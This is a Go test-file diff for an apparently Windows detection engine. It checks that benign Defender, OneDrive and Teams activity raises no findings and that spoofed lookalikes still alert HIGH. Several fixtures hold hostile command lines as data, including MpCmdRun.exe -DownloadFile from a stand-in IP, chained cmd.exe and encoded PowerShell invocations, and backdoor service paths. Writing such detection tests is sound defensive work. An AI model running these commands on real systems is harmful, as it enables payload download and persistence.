@@ -623,3 +623,374 @@ func containsStr(vals []string, want string) bool {
 	}
 	return false
 }
+
+func TestAntiFP_SuspiciousParentChildLineage_DefenderAndOneDrive(t *testing.T) {
+	ts := mustTime("2026-04-10T10:00:00Z")
+	r := suspiciousParentChildLineage{}
+
+	benign := []model.Event{
+		{
+			ID: "def-1", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "msmpeng.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MsMpEng.exe`,
+		},
+		{
+			ID: "def-2", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "mpdefendercoreservice.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpDefenderCoreService.exe`,
+		},
+		{
+			ID: "def-3", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "nissrv.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\NisSrv.exe`,
+		},
+		{
+			ID: "def-4", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "mpcmdrun.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpCmdRun.exe`,
+		},
+		{
+			ID: "def-5", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "svchost.exe", ProcessName: "msmpeng.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MsMpEng.exe`,
+		},
+		{
+			ID: "od-1", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "svchost.exe", ProcessName: "filecoauth.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Microsoft\OneDrive\24.100.0512.0001\FileCoAuth.exe`,
+			CommandLine: `"C:\Users\alice\AppData\Local\Microsoft\OneDrive\24.100.0512.0001\FileCoAuth.exe" -Embedding`,
+		},
+	}
+	if got := r.Evaluate(benign); len(got) != 0 {
+		t.Fatalf("benign Defender/OneDrive lineage produced findings: %+v", got)
+	}
+
+	// Spoofed paths or malicious command lines must STILL alert HIGH.
+	malicious := []model.Event{
+		{
+			ID: "mal-1", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "msmpeng.exe",
+			ProcessPath: `C:\ProgramData\FakeDefender\MsMpEng.exe`,
+		},
+		{
+			ID: "mal-2", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "services.exe", ProcessName: "mpcmdrun.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpCmdRun.exe`,
+			CommandLine: `MpCmdRun.exe -DownloadFile -url http://203.0.113.5/p.exe -path C:\Users\Public\p.exe`,
+		},
+		{
+			ID: "mal-3", EventType: model.EventProcessCreate, Timestamp: ts, Host: "WKSTN-1",
+			ParentProcessName: "svchost.exe", ProcessName: "filecoauth.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Temp\FileCoAuth.exe`,
+		},
+	}
+	got := r.Evaluate(malicious)
+	if len(got) != len(malicious) {
+		t.Fatalf("got %d findings for malicious lookalikes, want %d: %+v", len(got), len(malicious), got)
+	}
+	for _, f := range got {
+		if f.Severity != model.SeverityHigh {
+			t.Errorf("lookalike %q got severity %s, want high", f.Title, f.Severity)
+		}
+	}
+}
+
+func TestAntiFP_RegistryPersistenceExtended_PerUserSessionServices(t *testing.T) {
+	ts := mustTime("2026-04-10T10:00:00Z")
+	r := registryPersistenceExtended{}
+
+	benign := []model.Event{
+		{
+			ID: "pu-1", EventType: model.EventRegistryPersistence, Timestamp: ts, Host: "WKSTN-1",
+			RegistryPath: `HKLM\System\CurrentControlSet\Services\CDPUserSvc_127e03\ImagePath`,
+			FilePath:     `%SystemRoot%\system32\svchost.exe -k UnistackSvcGroup`,
+			Extra: map[string]string{
+				"registry_persistence_type": "service_image_path",
+				"value_data":                `%SystemRoot%\system32\svchost.exe -k UnistackSvcGroup`,
+			},
+		},
+		{
+			ID: "pu-2", EventType: model.EventRegistryPersistence, Timestamp: ts, Host: "WKSTN-1",
+			RegistryPath: `HKLM\System\CurrentControlSet\Services\BcastDVRUserService_162cd05\ImagePath`,
+			FilePath:     `C:\Windows\system32\svchost.exe -k BcastDVRUserService -p`,
+			Extra: map[string]string{
+				"registry_persistence_type": "service_image_path",
+				"value_data":                `C:\Windows\system32\svchost.exe -k BcastDVRUserService -p`,
+			},
+		},
+		{
+			ID: "pu-3", EventType: model.EventRegistryPersistence, Timestamp: ts, Host: "WKSTN-1",
+			RegistryPath: `HKLM\System\CurrentControlSet\Services\OneSyncSvc_deadbeef\ImagePath`,
+			FilePath:     `%SystemRoot%\system32\svchost.exe -k UnistackSvcGroup`,
+			Extra: map[string]string{
+				"registry_persistence_type": "service_image_path",
+			},
+		},
+	}
+	if got := r.Evaluate(benign); len(got) != 0 {
+		t.Fatalf("routine per-user session service clones produced findings: %+v", got)
+	}
+
+	// Malicious service with hex suffix pointing at non-svchost or chained shell must STILL fire.
+	malicious := []model.Event{
+		{
+			ID: "mal-1", EventType: model.EventRegistryPersistence, Timestamp: ts, Host: "WKSTN-1",
+			RegistryPath: `HKLM\System\CurrentControlSet\Services\CDPUserSvc_127e03\ImagePath`,
+			FilePath:     `C:\Users\Public\backdoor.exe`,
+			Extra: map[string]string{
+				"registry_persistence_type": "service_image_path",
+				"value_data":                `C:\Users\Public\backdoor.exe`,
+			},
+		},
+		{
+			ID: "mal-2", EventType: model.EventRegistryPersistence, Timestamp: ts, Host: "WKSTN-1",
+			RegistryPath: `HKLM\System\CurrentControlSet\Services\WpnUserService_127e03\ImagePath`,
+			FilePath:     `%SystemRoot%\system32\svchost.exe -k UnistackSvcGroup & cmd.exe /c whoami`,
+			Extra: map[string]string{
+				"registry_persistence_type": "service_image_path",
+				"value_data":                `%SystemRoot%\system32\svchost.exe -k UnistackSvcGroup & cmd.exe /c whoami`,
+			},
+		},
+	}
+	if got := r.Evaluate(malicious); len(got) != 2 {
+		t.Fatalf("malicious per-user service lookalikes got %d findings, want 2: %+v", len(got), got)
+	}
+}
+
+func TestAntiFP_ExplicitCredentialUse_Grouped(t *testing.T) {
+	base := mustTime("2026-04-10T10:00:00Z")
+	var events []model.Event
+	for i := 0; i < 50; i++ {
+		events = append(events, model.Event{
+			ID: "ec-" + string(rune('a'+i%26)) + "-" + string(rune('0'+i/26)), CaseID: "c1",
+			EventType: model.EventLogonExplicitCreds, Host: "DC01", User: "Administrator",
+			ProcessPath: `C:\Windows\System32\svchost.exe`,
+			Timestamp:   base.Add(time.Duration(i) * time.Minute),
+			Extra:       map[string]string{"target_user_name": "Administrator", "target_server_name": "DC01"},
+		})
+	}
+	events = append(events, model.Event{
+		ID: "ec-other", CaseID: "c1", EventType: model.EventLogonExplicitCreds, Host: "DC01",
+		User: "alice", Timestamp: base,
+		Extra: map[string]string{"target_user_name": "svc_backup", "target_server_name": "FILESRV"},
+	})
+
+	got := explicitCredentialUse{}.Evaluate(events)
+	if len(got) != 2 {
+		t.Fatalf("got %d findings, want 2 grouped findings: %+v", len(got), got)
+	}
+	var adminFinding *model.Finding
+	for i := range got {
+		if got[i].Severity != model.SeverityLow || got[i].Confidence != model.ConfidenceLow {
+			t.Errorf("severity/confidence = %s/%s, want low/low", got[i].Severity, got[i].Confidence)
+		}
+		if len(got[i].SupportingEvents) > 1 {
+			adminFinding = &got[i]
+		}
+	}
+	if adminFinding == nil {
+		t.Fatal("missing grouped Administrator -> Administrator finding")
+	}
+	if !adminFinding.FirstSeen.Equal(base) || !adminFinding.LastSeen.Equal(base.Add(49*time.Minute)) {
+		t.Errorf("window = %v..%v, want full 50-event span", adminFinding.FirstSeen, adminFinding.LastSeen)
+	}
+}
+
+func TestAntiFP_NewRegistryRunKey_DedupAndBenignExclusions(t *testing.T) {
+	base := mustTime("2026-04-10T10:00:00Z")
+	r := newRegistryRunKey{}
+
+	benign := []model.Event{
+		{
+			ID: "od-1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base,
+			EventType: model.EventRegistryRunKey,
+			FilePath:  `cmd.exe /c del /f /q "%LOCALAPPDATA%\Microsoft\OneDrive\StandaloneUpdater\OneDriveStandaloneUpdater.exe"`,
+			Extra:     map[string]string{"value_name": "Delete Cached Standalone Update Binary"},
+		},
+		{
+			ID: "od-2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(time.Second),
+			EventType: model.EventRegistryRunKey,
+			FilePath:  `cmd.exe /q /c del /q "C:\Users\alice\AppData\Local\Microsoft\OneDrive\Update\OneDriveSetup.exe"`,
+			Extra:     map[string]string{"value_name": "OneDriveSetup"},
+		},
+		{
+			ID: "teams-1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(2 * time.Second),
+			EventType: model.EventRegistryRunKey,
+			FilePath:  `C:\Users\alice\AppData\Local\Microsoft\Teams\Update.exe --processStart "Teams.exe" --process-start-args "--system-initiated"`,
+			Extra:     map[string]string{"value_name": "com.squirrel.Teams.Teams"},
+		},
+	}
+	if got := r.Evaluate(benign); len(got) != 0 {
+		t.Fatalf("benign OneDrive/Teams Run keys produced findings: %+v", got)
+	}
+
+	// Identical Run keys deduplicate into 1 finding, while chained/malicious lookalikes still fire HIGH.
+	mixed := []model.Event{
+		{
+			ID: "dup-1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base,
+			EventType: model.EventRegistryRunKey, FilePath: `C:\Users\alice\AppData\Local\Temp\beacon.exe`,
+			Extra: map[string]string{"value_name": "Updater"},
+		},
+		{
+			ID: "dup-2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(5 * time.Minute),
+			EventType: model.EventRegistryRunKey, FilePath: `C:\Users\alice\AppData\Local\Temp\beacon.exe`,
+			Extra: map[string]string{"value_name": "Updater"},
+		},
+		{
+			ID: "chain-1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base,
+			EventType: model.EventRegistryRunKey,
+			FilePath:  `cmd.exe /c del /f /q "%LOCALAPPDATA%\Microsoft\OneDrive\StandaloneUpdater\OneDriveStandaloneUpdater.exe" && C:\Users\Public\evil.exe`,
+			Extra:     map[string]string{"value_name": "FakeCleanup"},
+		},
+		{
+			ID: "chain-2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base,
+			EventType: model.EventRegistryRunKey,
+			FilePath:  `C:\Users\alice\AppData\Local\Microsoft\Teams\Update.exe --processStart "Teams.exe" && powershell -enc AAAA`,
+			Extra:     map[string]string{"value_name": "FakeTeams"},
+		},
+	}
+	got := r.Evaluate(mixed)
+	if len(got) != 3 {
+		t.Fatalf("got %d findings, want 3 (1 deduped Updater + 2 chained lookalikes): %+v", len(got), got)
+	}
+}
+
+func TestAntiFP_NetworkAfterExecution_OneDriveSync(t *testing.T) {
+	base := mustTime("2026-04-10T10:00:00Z")
+	r := networkAfterExecution{}
+
+	benign := []model.Event{
+		{
+			ID: "e1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 1001,
+			EventType: model.EventProcessCreate, ProcessName: "microsoft.sharepoint.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Microsoft\OneDrive\24.100.0512.0001\Microsoft.SharePoint.exe`,
+		},
+		{
+			ID: "n1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(10 * time.Second), PID: 1001,
+			EventType: model.EventNetworkConnection, ProcessName: "microsoft.sharepoint.exe", NetworkDest: "198.51.100.10",
+		},
+		{
+			ID: "e2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 1002,
+			EventType: model.EventProcessCreate, ProcessName: "onedrive.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Microsoft\OneDrive\OneDrive.exe`,
+		},
+		{
+			ID: "n2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(15 * time.Second), PID: 1002,
+			EventType: model.EventNetworkConnection, ProcessName: "onedrive.exe", NetworkDest: "198.51.100.11",
+		},
+		{
+			ID: "e3", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 1003,
+			EventType: model.EventProcessCreate, ProcessName: "onedrivestandaloneupdater.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe`,
+		},
+		{
+			ID: "n3", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(20 * time.Second), PID: 1003,
+			EventType: model.EventNetworkConnection, ProcessName: "onedrivestandaloneupdater.exe", NetworkDest: "198.51.100.12",
+		},
+	}
+	if got := r.Evaluate(benign); len(got) != 0 {
+		t.Fatalf("benign OneDrive sync produced findings: %+v", got)
+	}
+
+	// Spoofed OneDrive binary outside \AppData\Local\Microsoft\OneDrive\ MUST still fire HIGH.
+	spoof := []model.Event{
+		{
+			ID: "es", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 2001,
+			EventType: model.EventProcessCreate, ProcessName: "onedrive.exe",
+			ProcessPath: `C:\Users\alice\AppData\Local\Temp\OneDrive.exe`,
+		},
+		{
+			ID: "ns", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(10 * time.Second), PID: 2001,
+			EventType: model.EventNetworkConnection, ProcessName: "onedrive.exe", NetworkDest: "203.0.113.99",
+		},
+	}
+	got := r.Evaluate(spoof)
+	if len(got) != 1 || got[0].Severity != model.SeverityHigh {
+		t.Fatalf("spoofed OneDrive binary got %+v, want 1 HIGH finding", got)
+	}
+
+	// Verified Defender Platform binaries making outbound telemetry/update connections
+	// must NOT fire, while MpCmdRun.exe -DownloadFile MUST still fire HIGH.
+	defBenign := []model.Event{
+		{
+			ID: "de1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 3001,
+			EventType: model.EventProcessCreate, ProcessName: "mpdefendercoreservice.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpDefenderCoreService.exe`,
+		},
+		{
+			ID: "dn1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(10 * time.Second), PID: 3001,
+			EventType: model.EventNetworkConnection, ProcessName: "mpdefendercoreservice.exe", NetworkDest: "198.51.100.20",
+		},
+		{
+			ID: "de2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 3002,
+			EventType: model.EventProcessCreate, ProcessName: "msmpeng.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MsMpEng.exe`,
+		},
+		{
+			ID: "dn2", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(10 * time.Second), PID: 3002,
+			EventType: model.EventNetworkConnection, ProcessName: "msmpeng.exe", NetworkDest: "198.51.100.21",
+		},
+	}
+	if got := r.Evaluate(defBenign); len(got) != 0 {
+		t.Fatalf("benign Defender Platform network activity produced findings: %+v", got)
+	}
+
+	defMal := []model.Event{
+		{
+			ID: "dm1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base, PID: 3003,
+			EventType: model.EventProcessCreate, ProcessName: "mpcmdrun.exe",
+			ProcessPath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpCmdRun.exe`,
+			CommandLine: `MpCmdRun.exe -DownloadFile -url http://203.0.113.5/a.exe -path C:\Users\Public\a.exe`,
+		},
+		{
+			ID: "dmn1", CaseID: "c1", Host: "WKSTN-1", Timestamp: base.Add(5 * time.Second), PID: 3003,
+			EventType: model.EventNetworkConnection, ProcessName: "mpcmdrun.exe", NetworkDest: "203.0.113.5",
+		},
+	}
+	if got := r.Evaluate(defMal); len(got) != 1 || got[0].Severity != model.SeverityHigh {
+		t.Fatalf("MpCmdRun -DownloadFile got %+v, want 1 HIGH finding", got)
+	}
+}
+
+func TestAntiFP_ServicePersistence_DefenderPlatformServices(t *testing.T) {
+	ts := mustTime("2026-04-10T10:00:00Z")
+	r := servicePersistence{}
+
+	benign := []model.Event{
+		{
+			ID: "ds-1", EventType: model.EventServiceInstall, Timestamp: ts, Host: "WKSTN-1",
+			FilePath: `"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpDefenderCoreService.exe"`,
+			Extra:    map[string]string{"service_name": "Microsoft Defender Core Service"},
+		},
+		{
+			ID: "ds-2", EventType: model.EventServiceInstall, Timestamp: ts, Host: "WKSTN-1",
+			FilePath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MsMpEng.exe`,
+			Extra:    map[string]string{"service_name": "WinDefend"},
+		},
+		{
+			ID: "ds-3", EventType: model.EventServiceInstall, Timestamp: ts, Host: "WKSTN-1",
+			FilePath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\NisSrv.exe`,
+			Extra:    map[string]string{"service_name": "WdNisSvc"},
+		},
+	}
+	if got := r.Evaluate(benign); len(got) != 0 {
+		t.Fatalf("benign Defender Platform service installs produced findings: %+v", got)
+	}
+
+	// Chained args or non-Defender paths must STILL fire HIGH.
+	malicious := []model.Event{
+		{
+			ID: "dm-1", EventType: model.EventServiceInstall, Timestamp: ts, Host: "WKSTN-1",
+			FilePath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MpCmdRun.exe -DownloadFile -url http://203.0.113.5/x`,
+			Extra:    map[string]string{"service_name": "Microsoft Defender Core Service"},
+		},
+		{
+			ID: "dm-2", EventType: model.EventServiceInstall, Timestamp: ts, Host: "WKSTN-1",
+			FilePath: `C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26070.9-0\MsMpEng.exe && cmd.exe /c calc.exe`,
+			Extra:    map[string]string{"service_name": "WinDefend"},
+		},
+	}
+	if got := r.Evaluate(malicious); len(got) != 2 {
+		t.Fatalf("malicious Defender service lookalikes got %d findings, want 2: %+v", len(got), got)
+	}
+}
